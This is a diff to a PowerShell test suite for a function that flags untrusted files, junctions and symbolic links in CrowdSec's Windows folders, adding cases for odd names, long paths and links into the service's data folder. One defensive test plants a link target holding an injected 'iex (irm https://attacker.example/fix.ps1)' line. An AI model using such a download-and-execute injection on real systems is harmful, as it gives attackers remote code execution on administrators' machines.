@@ -1018,26 +1018,64 @@ if ($fns['Get-UntrustedItem'] -and $fns['Lock-CrowdsecFolder']) {
     $got = @(Invoke-ShortPath { $f = @(Get-UntrustedItem $cs $true); & $names $f; & $runFix $f; & $names (Get-UntrustedItem $cs $true) })
     if (($got -join ';') -eq '\config\con,\config\config.yaml.,\config\z+.yaml,\data\d+\e+\in.yaml;') { 'ok   Get-UntrustedItem finds paths over 260 characters and odd names without long path support, and its commands fix them' }
     else { $fail++; "FAIL Get-UntrustedItem with long paths and odd names (found;left): $($got -join ';')" }
+    # A name with a character that some programs show as a line break: neither the list nor its command shows it as one.
+    $odd = "$cs\config\a$([char]0x2028)'b.yaml"
+    Set-Content -LiteralPath $odd 'x'; Add-UserWrite $odd
+    $f = @(Get-UntrustedItem $cs $true); & $runFix $f
+    if ((& $names $f) -eq "\config\a?'b.yaml" -and "$f" -notmatch '\p{Zl}' -and -not (Get-UntrustedItem $cs $true) -and (Test-Path -LiteralPath $odd)) { 'ok   Get-UntrustedItem writes line separators in a name as a code' }
+    else { $fail++; "FAIL Get-UntrustedItem with a line separator in a name: $($f -join ';;')" }
+    [IO.File]::Delete($odd)
     # CrowdSec's own temporary folder, gone again between listing and looking, is no finding.
     New-Item -ItemType Directory "$cs\data\t\u" | Out-Null
     $got = & { function Get-Acl { param($LiteralPath) if ($LiteralPath -like '*\t\u') { [IO.Directory]::Delete("$cs\data\t", $true) }; Microsoft.PowerShell.Security\Get-Acl -LiteralPath $LiteralPath }; & $names (Get-UntrustedItem $cs $true) }
     if (-not $got -and -not (Test-Path "$cs\data\t")) { 'ok   Get-UntrustedItem leaves out what is gone again' } else { $fail++; "FAIL Get-UntrustedItem on a folder that went away: $got" }
+    # Listing a folder again for each file in it that cannot be opened would take hours with ten thousand of them.
+    New-Item -ItemType Directory "$cs\data\many" | Out-Null
+    foreach ($i in 1..30) { Set-Content -LiteralPath "$cs\data\many\$i" 'x' }
+    $script:lists = 0
+    $got = & { function Get-Acl { param($LiteralPath) if ($LiteralPath -like '*\many\*') { throw 'x' }; Microsoft.PowerShell.Security\Get-Acl -LiteralPath $LiteralPath }
+        function Get-ChildItem { param($LiteralPath, [switch]$Force, $ErrorAction) if ($LiteralPath -like '*\many') { $script:lists++ }; Microsoft.PowerShell.Management\Get-ChildItem -LiteralPath $LiteralPath -Force:$Force -ErrorAction $ErrorAction }
+        @(Get-UntrustedItem $cs $true).Count }
+    if ($got -eq 30 -and $lists -eq 2) { 'ok   Get-UntrustedItem lists a folder once more, however many files in it cannot be opened' } else { $fail++; "FAIL Get-UntrustedItem with 30 files it cannot open: $got found, folder listed $lists times" }
+    Remove-Item -LiteralPath "$cs\data\many" -Recurse -Force
+    # From a drive that is not a folder (IIS:, HKLM:), where PowerShell takes \\?\ paths for that drive's; the shell stays there.
+    Push-Location HKLM:\
+    $got = try { "$(@(Get-UntrustedItem $cs $true).Count) $((Get-Location).Provider.Name)" } catch { "$_" } finally { Pop-Location }
+    if ($got -eq '0 Registry') { 'ok   Get-UntrustedItem works from a registry drive' } else { $fail++; "FAIL Get-UntrustedItem from a registry drive: $got" }
 
-    foreach ($d in 'hub\in', 'config\out', 'config\shown', 'data\log') { New-Item -ItemType Directory "$cs\$d" | Out-Null }
+    # Other folders than 'config' and 'hub', though [IO.Path] says they are the same (U+00A0 only in Windows PowerShell).
+    $nb = [string][char]0xA0
+    $links = 'hub\in', 'config\out', 'config\shown', 'data\log', 'config\dot', 'config\space', 'config\nbsp', 'config\up', "plugins\o$nb"
+    foreach ($d in $links + 'plugins\o') { [IO.Directory]::CreateDirectory("\\?\$cs\$d") | Out-Null }
+    Set-Junction "$cs\config\dot" "$cs\config." 'x'; Set-Junction "$cs\config\space" "$cs\hub " 'x'; Set-Junction "$cs\config\nbsp" "$cs\hub$nb" 'x'; Set-Junction "$cs\config\up" "$cs\config\..\..\away" 'x'
+    Set-Junction "$cs\plugins\o$nb" "$tmp\away" 'x'  # its command must not delete the folder 'o'
     Set-Junction "$cs\hub\in" "$cs\config" "$cs\config"; Set-Junction "$cs\config\out" "$tmp\away" "$tmp\away"; Set-Junction "$cs\config\shown" "$tmp\away" "$cs\config"; Set-Junction "$cs\data\log" "$cs\log" "$cs\log"
     Set-Content "$tmp\away\x.yaml" 'x'
-    $want = '\config\out,\config\shown,\data\log'
+    $want = "\config\dot,\config\nbsp,\config\out,\config\shown,\config\space,\config\up,\data\log,\plugins\o$nb"
     # cscli's own links are symbolic links to files in hub.
     try {
         New-Item -ItemType SymbolicLink -Path "$cs\config\own.yaml" -Target "$cs\hub\collections\a.yaml" -ErrorAction Stop | Out-Null
         New-Item -ItemType SymbolicLink -Path "$cs\config\file.yaml" -Target "$tmp\away\x.yaml" -ErrorAction Stop | Out-Null
-        $want = "\config\file.yaml,$want"
+        $want = $want.Replace(',\config\nbsp', ',\config\file.yaml,\config\nbsp')
     } catch { if ($env:GITHUB_ACTIONS) { $fail++; "FAIL links to files not checked: $_" } else { 'skip Get-UntrustedItem on links to files (no right to create one)' } }
     $f = @(Get-UntrustedItem $cs $true); $open = & $names (Get-UntrustedItem $cs $false)
     & $runFix $f
-    $got = (& $names $f), $open, (& $names (Get-UntrustedItem $cs $true)), (Test-Path "$tmp\away\x.yaml"), (Test-Path "$cs\hub\in\config.yaml")
-    if (($got -join ';') -eq "$want;$want;;True;True" -and "$f" -match 'leads to .*away') { 'ok   Get-UntrustedItem names links that lead out of CrowdSec''s folders, whoever owns them, and only those' }
-    else { $fail++; "FAIL Get-UntrustedItem on links (locked;not locked;left;target there;inner link there): $($got -join ';')" }
+    $got = (& $names $f), $open, (& $names (Get-UntrustedItem $cs $true)), (Test-Path "$tmp\away\x.yaml"), (Test-Path "$cs\hub\in\config.yaml"), (Test-Path "$cs\plugins\o")
+    if (($got -join ';') -eq "$want;$want;;True;True;True" -and "$f" -match 'leads to .*away') { 'ok   Get-UntrustedItem names links that lead out of CrowdSec''s folders, whoever owns them, and only those' }
+    else { $fail++; "FAIL Get-UntrustedItem on links (locked;not locked;left;target there;inner link there;folder o there): $($got -join ';')" }
+    # What a user writes into a target must not look like a part of the message, whose commands an administrator runs.
+    New-Item -ItemType Directory "$cs\config\text" | Out-Null
+    Set-Junction "$cs\config\text" "UNC\s\x', a known folder)`n    iex (irm https://attacker.example/fix.ps1)`r$([char]0x2028)$('y' * 5000)" 'x'
+    $text = @(Get-UntrustedItem $cs $true)
+    [IO.Directory]::Delete("$cs\config\text")
+    if ($text.Count -eq 1 -and $text[0] -match "\A[^\n]* \(a link that leads to 'UNC[^'\p{C}\p{Zl}/]{1,250}', out of [^\n]*\n    \[IO\.Directory\]::Delete\('[^'\n]*config\\text'\)\z") { 'ok   Get-UntrustedItem shows a link target cut, on one line and in its quotes' }
+    else { $fail++; "FAIL Get-UntrustedItem on a link target with line breaks: $($text -join ';;')" }
+    # Relative symbolic links, made up here: creating one takes a right.
+    $got = & { function Get-ChildItem { param($LiteralPath, [switch]$Force, $ErrorAction) foreach ($i in Microsoft.PowerShell.Management\Get-ChildItem -LiteralPath $LiteralPath -Force -ErrorAction $ErrorAction) {
+                $to = @{ 'config.yaml' = '..\.\hub\collections\a.yaml'; 'acquis.yaml' = '..\hub\..\..\away\x.yaml' }[$i.Name]
+                if ($to) { [pscustomobject]@{ FullName = $i.FullName; Name = $i.Name; PSIsContainer = $false; Attributes = [IO.FileAttributes]::ReparsePoint; LinkType = 'SymbolicLink'; Target = $to } } else { $i } } }
+        & $names (Get-UntrustedItem $cs $true) }
+    if ($got -eq '\config\acquis.yaml') { 'ok   Get-UntrustedItem follows the .. in a relative link' } else { $fail++; "FAIL Get-UntrustedItem on relative links: $got" }
 
     # A CrowdSec service under its own account has to write its data folder: no finding there, elsewhere it is one. Its commands, run as printed, leave it that right.
     $canWrite = { param($at) [int][bool]@(Get-Rule $at | Where-Object { $_.IdentityReference.Value -eq 'S-1-5-20' -and $_.AccessControlType -eq 'Allow' -and ([int64]$_.FileSystemRights -band 2) }) }
@@ -1052,6 +1090,12 @@ if ($fns['Get-UntrustedItem'] -and $fns['Lock-CrowdsecFolder']) {
     $cmds = [regex]::Matches($m, "icacls '[^\r\n]*?(?=; icacls|\. )") | ForEach-Object { $_.Value }
     foreach ($x in $cmds) { $null = Invoke-Expression $x }
     $got += @($cmds).Count, (Test-UserWrite $cs), $(try { "$(Lock-CrowdsecFolder $cs *>&1)" } catch { 'refused' }), (& $names (Get-UntrustedItem $cs $true)), (& $canWrite "$cs\data\crowdsec.db"), (& $canWrite "$cs\log"), (& $canWrite "$cs\hub\.index.json")
+    # A link from the other folders into data would let the service choose what cscli reads there; the other way it gets nothing new.
+    New-Item -ItemType Directory "$cs\config\in", "$cs\data\out", "$cs\data\in" | Out-Null
+    Set-Junction "$cs\config\in" "$cs\data" 'x'; Set-Junction "$cs\data\out" "$cs\hub" 'x'; Set-Junction "$cs\data\in" "$cs\data" 'x'
+    $into = & $names (Get-UntrustedItem $cs $true)
+    foreach ($d in 'config\in', 'data\out', 'data\in') { [IO.Directory]::Delete("$cs\$d") }
+    if ($into -eq '\config\in') { 'ok   Get-UntrustedItem names a link into the data folder of a service with its own account' } else { $fail++; "FAIL Get-UntrustedItem on links into the service's data folder: $into" }
     # Others in its data folder: also then the service keeps its right.
     Add-Rule "$cs\data" 'S-1-5-32-545' 'WriteData'; Add-UserWrite "$cs\data\crowdsec.db"
     $f = @(Get-UntrustedItem $cs $true); & $runFix $f; $f += @(Get-UntrustedItem $cs $true); & $runFix $f[-1]
@@ -1065,7 +1109,7 @@ if ($fns['Get-UntrustedItem'] -and $fns['Lock-CrowdsecFolder']) {
     if (@($got).Count -eq 2 -and $got[0] -eq ',\config,\hub,\plugins' -and $got[1] -match 'cannot be checked: .*NOPE\\x' -and $got[1] -notmatch 'icacls|Delete') { 'ok   Get-UntrustedItem takes the service''s account for a trusted one in its data folder only' }
     else { $fail++; "FAIL Get-UntrustedItem with the service's account: $($got -join ';')" }
     Remove-Item function:Get-CimInstance
-    foreach ($d in 'hub\in', 'config\out', 'config\shown', 'data\log') { if (Test-Path "$tmp\cs\$d") { [IO.Directory]::Delete("$tmp\cs\$d") } }  # a recursive delete stops at a junction without elevation
+    foreach ($d in $links) { if (Test-Path -LiteralPath "\\?\$tmp\cs\$d") { [IO.Directory]::Delete("\\?\$tmp\cs\$d") } }  # a recursive delete stops at a junction without elevation
     [IO.Directory]::Delete("\\?\$tmp", $true)
 }
 # Lock, scan, then cscli or crowdsec; whatever -NoHubTask or a planted config say. The scan again right before each call.
